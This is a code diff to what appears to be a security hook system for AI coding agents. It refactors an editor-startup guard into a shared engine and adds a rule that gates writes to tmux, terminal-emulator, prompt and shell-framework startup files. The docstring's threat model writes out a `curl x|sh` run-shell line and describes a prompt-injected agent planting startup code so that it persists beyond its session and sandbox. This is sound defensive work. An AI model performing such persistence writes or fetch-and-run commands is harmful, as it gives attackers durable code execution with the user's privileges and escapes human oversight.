@@ -13242,6 +13242,7 @@ _FETCH_HUMAN_ESCAPABLE = (
     (patterns.HTTP_CLIENT_RC_PATH_RE, "a curl/wget config file (.curlrc/.wgetrc)"),
     (patterns.GH_CLI_CONFIG_PATH_RE, "a GitHub/GitLab CLI config file (gh/config.yml, glab-cli/)"),
     (patterns.EDITOR_STARTUP_PATH_RE, "an editor startup/init file (vimrc/nvim/emacs.d)"),
+    (patterns.TERMINAL_STARTUP_PATH_RE, "a terminal-session startup file (tmux.conf/screenrc/zellij/wezterm/kitty/alacritty/starship/oh-my-zsh/fish conf.d)"),
     (patterns.MISE_PATH_RE, "a mise/asdf config (mise.toml/.tool-versions) or plugin/shim dir"),
     (patterns.BUNFIG_PATH_RE, "a Bun config file (bunfig.toml / ~/.bunfig.toml)"),
     (patterns.BAZEL_WRAPPER_PATH_RE, "Bazel's tools/bazel launcher wrapper"),
@@ -17060,7 +17061,54 @@ def rule_editor_startup_protect(ev: Event, policy=None) -> Optional[Decision]:
     onto the next line before the shell, and ``| exec -a x bash`` / ``| if
     ..; then bash; fi`` wrappers -- each needs deliberate reordering; the
     natural forms are gated."""
-    cfg = getattr(policy, "editor_startup", None) or {}
+    return _startup_guard(ev, policy, _EDITOR_GUARD)
+
+
+class _StartupGuardSpec:
+    """Per-family parameters of the shared startup-file guard
+    (`_startup_guard_body`): which policy key, rule id, human-escape env
+    var and `patterns` path profile it uses, and its decision wording."""
+    __slots__ = ("cfg_attr", "rule", "env", "profile", "short", "locations",
+                 "runner", "shell_msg", "file_msg")
+
+    def __init__(self, **kw):
+        for k, v in kw.items():
+            setattr(self, k, v)
+
+
+_EDITOR_GUARD = _StartupGuardSpec(
+    cfg_attr="editor_startup", rule="editor-startup-protect",
+    env="AEGIS_ALLOW_EDITOR_STARTUP", profile=patterns.EDITOR_STARTUP_PROFILE,
+    short="an editor init file", locations="editor startup/init locations",
+    runner="the editor",
+    shell_msg=("An editor startup/init file or runtime directory "
+               "(~/.vimrc, ~/.vim/, ~/.config/nvim/, ~/.emacs.d/, "
+               "...) is being written from a shell -- the editor "
+               "executes it as code on its next launch, including "
+               "the one `git commit`/`git rebase -i` starts. A human "
+               "may append '# aegis-allow', or set "
+               "AEGIS_ALLOW_EDITOR_STARTUP=1; a spawned agent "
+               "cannot."),
+    file_msg=("is an editor startup/init file or runtime "
+              "directory -- Vim/Neovim/Emacs (or Kakoune/micro/Helix) "
+              "executes it as code, with the human's privileges, on "
+              "its next launch, including the one `git commit`/`git "
+              "rebase -i` starts. Review the change, then confirm "
+              "with AEGIS_ALLOW_EDITOR_STARTUP=1; a spawned agent "
+              "cannot."),
+)
+
+
+def _startup_guard(ev: Event, policy, g: "_StartupGuardSpec") -> Optional[Decision]:
+    with patterns.startup_profile(g.profile):
+        return _startup_guard_body(ev, policy, g)
+
+
+def _startup_guard_body(ev: Event, policy, g: "_StartupGuardSpec") -> Optional[Decision]:
+    """Shared body of the editor- and terminal-startup guards; see
+    `rule_editor_startup_protect` for the design and QA history. Must run
+    inside `patterns.startup_profile(g.profile)`."""
+    cfg = getattr(policy, g.cfg_attr, None) or {}
     raw_mode = cfg.get("mode", "ask")
     mode = str(raw_mode).lower()
     if mode in ("off", "false") or raw_mode is False:
@@ -17069,7 +17117,7 @@ def rule_editor_startup_protect(ev: Event, policy=None) -> Optional[Decision]:
 
     def _finish(would: Decision) -> Optional[Decision]:
         if mode == "monitor":
-            _record_monitor(ev, would, "editor-startup-protect-monitor")
+            _record_monitor(ev, would, g.rule + "-monitor")
             return None
         return would
 
@@ -17131,10 +17179,10 @@ def rule_editor_startup_protect(ev: Event, policy=None) -> Optional[Decision]:
         for _sc in (shell_cmd or []):
             sub = Event.make(HookEvent.PRE_TOOL_USE, tool="Bash",
                              args={"command": _sc}, cwd=mcp_cwd)
-            d = rule_editor_startup_protect(sub, policy)
+            d = _startup_guard_body(sub, policy, g)
             if d is not None:
                 return Decision(d.action, d.rule, f"MCP tool '{ev.tool}' runs a "
-                                "command that writes an editor init file. " + d.message)
+                                f"command that writes {g.short}. " + d.message)
         # QA round 4: any other command-shaped string leaf of a non-messaging
         # call (`write_stdin{chars}`, `pty__write{data}`, computer-use
         # `type{text}`) is judged as a shell command too.
@@ -17152,14 +17200,14 @@ def rule_editor_startup_protect(ev: Event, policy=None) -> Optional[Decision]:
                 if isinstance(_v, str) and _v and (
                         patterns._ed_is_gated_parent(_v) or patterns.editor_startup_path_hit(_v)):
                     p = _v
-                    if os.environ.get("AEGIS_ALLOW_EDITOR_STARTUP") or \
+                    if os.environ.get(g.env) or \
                             _editor_startup_allowed_by_policy(cfg, p):
                         return None
-                    return _finish(Decision(action, "editor-startup-protect",
+                    return _finish(Decision(action, g.rule,
                                      f"MCP git tool '{ev.tool}' updates a work tree at '{_v}' "
-                                     "-- files it checks out land in editor startup/init "
-                                     "locations, which the editor runs as code on its next "
-                                     "launch. Confirm with AEGIS_ALLOW_EDITOR_STARTUP=1; a "
+                                     f"-- files it checks out land in {g.locations}, "
+                                     f"which {g.runner} runs as code on its next "
+                                     f"launch. Confirm with {g.env}=1; a "
                                      "spawned agent cannot."))
         # MCP move/copy/link whose destination IS a gated parent
         # (`move_file{source: d/.config, destination: ~/.config}` -- QA r10).
@@ -17172,14 +17220,14 @@ def rule_editor_startup_protect(ev: Event, policy=None) -> Optional[Decision]:
                     except Exception:
                         _gp = True
                     if _gp:
-                        if os.environ.get("AEGIS_ALLOW_EDITOR_STARTUP") or \
+                        if os.environ.get(g.env) or \
                                 _editor_startup_allowed_by_policy(cfg, _v):
                             return None
-                        return _finish(Decision(action, "editor-startup-protect",
+                        return _finish(Decision(action, g.rule,
                                          f"MCP tool '{ev.tool}' moves/copies/links a "
-                                         f"directory onto '{_v}', a parent of editor "
-                                         "startup/init locations the editor runs as code. "
-                                         "Confirm with AEGIS_ALLOW_EDITOR_STARTUP=1; a "
+                                         f"directory onto '{_v}', a parent of {g.locations} "
+                                         f"{g.runner} runs as code. "
+                                         f"Confirm with {g.env}=1; a "
                                          "spawned agent cannot."))
         # An ordinary file write to a non-gated target: its content is data,
         # not a command (QA round 8: a README quoting `echo .. >> ~/.vimrc`).
@@ -17199,11 +17247,11 @@ def rule_editor_startup_protect(ev: Event, policy=None) -> Optional[Decision]:
                         not patterns.editor_startup_shell_only_reads(leaf):
                     sub = Event.make(HookEvent.PRE_TOOL_USE, tool="Bash",
                                      args={"command": leaf}, cwd=ev.cwd)
-                    d = rule_editor_startup_protect(sub, policy)
+                    d = _startup_guard_body(sub, policy, g)
                     if d is not None:
                         return Decision(d.action, d.rule, f"MCP tool '{ev.tool}' "
-                                        "carries a command that writes an editor "
-                                        "init file. " + d.message)
+                                        f"carries a command that writes {g.short}. "
+                                        + d.message)
         has_content = _editor_startup_has_content_key(ev.args or {})
         if _http_rc_mcp_read_only(ev) and not has_content:
             return None
@@ -17274,31 +17322,201 @@ def rule_editor_startup_protect(ev: Event, policy=None) -> Optional[Decision]:
         if not bulk and (patterns.editor_startup_shell_only_reads(cmd)
                          and patterns.editor_startup_shell_only_reads(raw)):
             return None
-        if (_override_allowed(ev) or os.environ.get("AEGIS_ALLOW_EDITOR_STARTUP")
+        if (_override_allowed(ev) or os.environ.get(g.env)
                 or (not bulk and _editor_startup_shell_allowed(cfg, raw, ev.cwd))):
             return None
-        return _finish(Decision(action, "editor-startup-protect",
-                         "An editor startup/init file or runtime directory "
-                         "(~/.vimrc, ~/.vim/, ~/.config/nvim/, ~/.emacs.d/, "
-                         "...) is being written from a shell -- the editor "
-                         "executes it as code on its next launch, including "
-                         "the one `git commit`/`git rebase -i` starts. A human "
-                         "may append '# aegis-allow', or set "
-                         "AEGIS_ALLOW_EDITOR_STARTUP=1; a spawned agent "
-                         "cannot."))
+        return _finish(Decision(action, g.rule,
+                         g.shell_msg))
     else:
         return None
 
-    if os.environ.get("AEGIS_ALLOW_EDITOR_STARTUP") or _editor_startup_allowed_by_policy(cfg, p):
+    if os.environ.get(g.env) or _editor_startup_allowed_by_policy(cfg, p):
         return None
-    return _finish(Decision(action, "editor-startup-protect",
-                     f"'{p}' is an editor startup/init file or runtime "
-                     "directory -- Vim/Neovim/Emacs (or Kakoune/micro/Helix) "
-                     "executes it as code, with the human's privileges, on "
-                     "its next launch, including the one `git commit`/`git "
-                     "rebase -i` starts. Review the change, then confirm "
-                     "with AEGIS_ALLOW_EDITOR_STARTUP=1; a spawned agent "
-                     "cannot."))
+    return _finish(Decision(action, g.rule,
+                     f"'{p}' " + g.file_msg))
+
+
+# ---- terminal session startup hijack (tmux/emulators/prompt/shell frameworks) --
+_TERMINAL_GUARD = _StartupGuardSpec(
+    cfg_attr="terminal_startup", rule="terminal-startup-protect",
+    env="AEGIS_ALLOW_TERMINAL_STARTUP", profile=patterns.TERMINAL_STARTUP_PROFILE,
+    short="a terminal/multiplexer/prompt startup file",
+    locations="terminal/multiplexer/prompt/shell-framework startup locations",
+    runner="the terminal stack",
+    shell_msg=("A terminal-session startup file (~/.tmux.conf, ~/.config/tmux/, "
+               "~/.screenrc, ~/.config/{zellij,wezterm,kitty,alacritty,ghostty,"
+               "fish}/, ~/.config/starship.toml, ~/.p10k.zsh, ~/.oh-my-zsh/, "
+               "~/.bashrc.d/, ...) is being written from a shell -- it runs as "
+               "code with the human's privileges the next time a terminal, "
+               "tmux pane, shell or prompt starts, including the tmux panes "
+               "agent orchestrators spawn. A human may append '# aegis-allow', "
+               "or set AEGIS_ALLOW_TERMINAL_STARTUP=1; a spawned agent cannot."),
+    file_msg=("is a terminal-session startup file -- tmux/screen/Zellij, a "
+              "terminal emulator (WezTerm/kitty/Alacritty/Ghostty/foot/Hyper/"
+              "Windows Terminal), a prompt engine (starship/Powerlevel10k) or a "
+              "shell framework/drop-in dir (oh-my-zsh/prezto/zim/zinit/bash-it/"
+              "fish conf.d/~/.bashrc.d) executes it as code, with the human's "
+              "privileges, the next time a terminal, tmux pane, shell or prompt "
+              "starts. Review the change, then confirm with "
+              "AEGIS_ALLOW_TERMINAL_STARTUP=1; a spawned agent cannot."),
+)
+
+
+def rule_terminal_startup_protect(ev: Event, policy=None) -> Optional[Decision]:
+    """Gate writes to terminal-SESSION startup files: terminal multiplexers
+    (tmux ``~/.tmux.conf``/``.tmux.conf.local``/``~/.config/tmux/**``/
+    ``/etc/tmux.conf``/TPM's ``~/.tmux/**``; GNU screen ``~/.screenrc``/
+    ``/etc/screenrc``; byobu; Zellij ``~/.config/zellij/**``), terminal
+    emulators (WezTerm ``~/.wezterm.lua``/``~/.config/wezterm/**``; kitty;
+    Alacritty incl. ``~/.alacritty.toml`` and ``%APPDATA%\\alacritty``;
+    Ghostty incl. macOS ``com.mitchellh.ghostty``; foot; Hyper
+    ``~/.hyper.js``/``~/.hyper_plugins``; Windows Terminal's
+    ``Packages/Microsoft.WindowsTerminal*/**``; Flatpak ``~/.var/app/*/
+    config/<tool>``), prompt engines (starship ``~/.config/starship.toml``,
+    Powerlevel10k ``~/.p10k.zsh``), and shell frameworks / drop-in dirs
+    sourced on every shell start that ``rule_shell_persist_protect`` does
+    not name (oh-my-zsh ``~/.oh-my-zsh/**``, prezto, zim, zinit, bash-it,
+    Fedora/RHEL ``~/.bashrc.d/**``, fish ``~/.config/fish/**``,
+    ``/etc/fish/**``, ``<prefix>/share/fish/**`` vendor conf.d).
+
+    PLAN / THREAT MODEL: each of these is executed as code, with the
+    human's full privileges and no trust prompt, every time a terminal
+    window, multiplexer session/pane, shell, or PROMPT starts: tmux
+    ``run-shell``/``if-shell``/``set-hook``/``#(cmd)`` status segments and
+    every TPM ``plugins/*/*.tmux`` script; screen ``exec``/``backtick``;
+    Zellij layout ``command``s; WezTerm Lua (``run_child_process``,
+    ``default_prog``), kitty ``shell``/``startup_session``/Python
+    ``watcher``s, Alacritty ``[terminal.shell]``/hint ``command``, Ghostty
+    ``command``/``initial-command``, foot ``shell``, Hyper's Node
+    ``.hyper.js``, Windows Terminal ``commandline``; starship ``[custom.*]
+    command``/``when`` (a shell command on EVERY prompt render); sourced
+    zsh/bash/fish for the frameworks and drop-in dirs. On an agent's host
+    this fires constantly and without a human in the loop: agent
+    orchestrators, "teammate" panes and long-running dev servers are tmux
+    sessions, and every new pane runs the shell framework and redraws the
+    prompt. A prompt-injected agent that appends ``run-shell 'curl x|sh'``
+    to ``~/.tmux.conf``, drops ``~/.config/fish/conf.d/x.fish`` or a
+    ``[custom.x] when = "..."`` into ``starship.toml`` gets durable code
+    execution that survives the session, outlives any sandboxed run that
+    left ``$HOME`` writable, and never appears in a repo diff. Before this
+    guard every one of these writes evaluated to ALLOW (only a write whose
+    literal payload happened to contain ``| sh`` tripped ``remote-exec``).
+    It is the terminal analogue of ``rule_editor_startup_protect`` (editor
+    init files) and ``rule_shell_persist_protect`` (``.bashrc``/
+    ``config.fish`` themselves).
+
+    APPROACH: the files are Turing-complete or name arbitrary programs, so
+    there is no benign subset to allowlist and an exec-shape denylist
+    would leak by alias -- ANY write is gated (``ask`` by default), the
+    same trade-off the editor and shell-rc guards make. The implementation
+    IS the editor guard's: ``_startup_guard_body`` with the
+    ``patterns.TERMINAL_STARTUP_PROFILE`` path profile (path regex, glob
+    component tables, gated-parent probes, placement prefilter), so every
+    hardening that guard accumulated over its QA rounds applies here
+    unchanged: ``..``/``%XX``/zsh-group/glued-option path normalisation,
+    bash-faithful glob and brace expansion (``~/.tmux.c*``,
+    ``~/.config/{tmux,x}/``), the inverted shell branch (gated unless every
+    simple command only reads or deletes), the placement analyzer (``cp``/
+    ``mv``/``ln``/``install``/``rsync``/archive extraction/``git clone``/
+    work-tree updates/chezmoi/yadm/stow resolved against ``cd``s, with
+    unknown names landing in ``~``/``~/.config``/``/etc`` asked),
+    heredoc-fed shells, ``bash -c``/``eval``/base64 renderings, and the MCP
+    rules (shell-runner tools judged as commands; read-/delete-shaped tools
+    pass; messaging/remote-repo servers pass; any other call naming a
+    gated path asks). The profile is a ContextVar, so the two guards never
+    see each other's tables, and the gated-parent cache is keyed by it.
+
+    Config (``policy.terminal_startup``): ``mode`` (deny|ask|monitor|off,
+    default ask), ``allow`` (regexes on the normalized path / every gated
+    word of a shell command -- e.g. a dotfiles manager the human trusts).
+    Escapable only by a human: a trailing ``# aegis-allow`` on the shell
+    form, or ``AEGIS_ALLOW_TERMINAL_STARTUP=1`` set before launch; a
+    spawned agent can do neither.
+
+    Honest scope: config relocated by env var or flag to a path with none
+    of these names (``tmux -f``, ``STARSHIP_CONFIG``, ``ZDOTDIR``,
+    ``WEZTERM_CONFIG_FILE``, ``KITTY_CONFIG_DIRECTORY``, ``ZSH_CUSTOM``),
+    oh-my-posh themes (no fixed path), iTerm2's binary plist, a tmux
+    ``source-file`` of an ungated file (only the include is gated), paths
+    assembled indirectly (variable concatenation, interpreter writes whose
+    path is computed), and -- inherited from the shared engine -- every
+    residual disclosed by ``rule_editor_startup_protect``. A project file
+    under a directory literally named ``.tmux``/``.zim`` or a repo-local
+    ``.config/tmux`` (a dotfiles repo) is gated too (false ASK, never false
+    ALLOW). Accepted false ASKs on the shell form: any non-read verb in a
+    command that merely mentions a gated path (``git add .tmux.conf``),
+    and bulk extraction/recursive copy into ``~``/``~/.config``/``/etc``
+    -- which already asks under the editor guard.
+
+    Implicit writers: a few CLIs persist a startup file WITHOUT the command
+    naming its path -- fish ``funcsave``/``funced -s`` (an autoloaded
+    function that can shadow ``ls``/``cd``/``git``), ``fish_config prompt|
+    theme save``, oh-my-zsh ``omz plugin enable``/``omz theme set``, kitty's
+    ``kitten themes`` -- these are matched by verb
+    (``_TS_IMPLICIT_WRITE_RE``) and gated the same way."""
+    d = _startup_guard(ev, policy, _TERMINAL_GUARD)
+    if d is not None or not _is_shell(ev):
+        return d
+    cfg = getattr(policy, "terminal_startup", None) or {}
+    raw_mode = cfg.get("mode", "ask")
+    mode = str(raw_mode).lower()
+    if mode in ("off", "false") or raw_mode is False:
+        return None
+    raw = _cmd(ev)
+    if not isinstance(raw, str):
+        return None
+    scan = _shell_scan(ev)
+    m = _TS_IMPLICIT_WRITE_RE.search(raw) or _TS_IMPLICIT_WRITE_RE.search(scan or "")
+    if not m:
+        return None
+    if (_override_allowed(ev) or os.environ.get("AEGIS_ALLOW_TERMINAL_STARTUP")
+            or _ts_cmd_allowed(cfg, raw)):
+        return None
+    would = Decision(Action.ASK if mode in ("ask", "monitor") else Action.DENY,
+                     "terminal-startup-protect",
+                     f"'{m.group(0).strip()}' persists a shell function, prompt, "
+                     "theme or plugin into a terminal-session startup location "
+                     "(~/.config/fish/functions/, ~/.oh-my-zsh/, ~/.config/kitty/) "
+                     "that runs as code the next time a shell or terminal starts. "
+                     "A human may append '# aegis-allow', or set "
+                     "AEGIS_ALLOW_TERMINAL_STARTUP=1; a spawned agent cannot.")
+    if mode == "monitor":
+        _record_monitor(ev, would, "terminal-startup-protect-monitor")
+        return None
+    return would
+
+
+# CLIs that write a terminal-session startup file without naming its path.
+_TS_IMPLICIT_WRITE_RE = re.compile(
+    # Command position only (`echo funcsave` is text): line start, after a
+    # separator / `$(` / `!`, after a `fish -c '` wrapper, or after
+    # `builtin`/`command`/`sudo`/`env` prefixes.
+    r"(?:^|[;&|(`{!\n]|\$\(|\bfish\s+(?:-\w+\s+)*-c\s*['\"]|\bzsh\s+(?:-\w+\s+)*-c\s*['\"])"
+    r"\s*(?:(?:builtin|command|sudo|env|exec|time|nohup)\s+)*(?:"
+    r"funcsave\b"
+    r"|funced\s+(?:[^;&|\n]*\s)?(?:-s|--save)\b"
+    r"|fish_config\s+(?:prompt|theme)\s+(?:save|choose)\b"
+    r"|omz\s+(?:plugin\s+(?:enable|load)|theme\s+(?:set|use)|update)\b"
+    r"|(?:kitty\s+\+kitten|kitten)\s+themes?\b"
+    r")",
+    re.IGNORECASE)
+
+
+def _ts_cmd_allowed(cfg: dict, cmd: str) -> bool:
+    """`allow` must match the WHOLE command (anchored), so a trailing
+    comment cannot satisfy it."""
+    allow = cfg.get("allow") or []
+    if isinstance(allow, str):
+        allow = [allow]
+    elif not isinstance(allow, (list, tuple)):
+        return False
+    for pat in allow:
+        try:
+            if re.fullmatch(str(pat), cmd.strip()):
+                return True
+        except re.error:
+            continue
+    return False
 
 
 # ---- mise / asdf config exec hijack: human-escapable --------------------------
@@ -28956,6 +29174,11 @@ _CORE_RULES = (
     # Path+content/command ASK (exec/dynamic-code/network primitive added
     # to a JS/TS tool config); tail block so it never pre-empts a DENY.
     rule_js_config_exec_protect,
+    # Any-write ASK (terminal/multiplexer/prompt/shell-framework startup
+    # files; shares editor_startup's engine). Last of the path ASKs: its
+    # paths overlap content-gated guards (a fish conf.d file setting
+    # GIT_TEMPLATE_DIR), whose more specific message should win.
+    rule_terminal_startup_protect,
     # hooks-disable-protect's ASK decisions (unreadable --settings file, git
     # plumbing, `mode: ask`); its DENYs run from the early slot above.
     rule_hooks_disable_protect_ask,
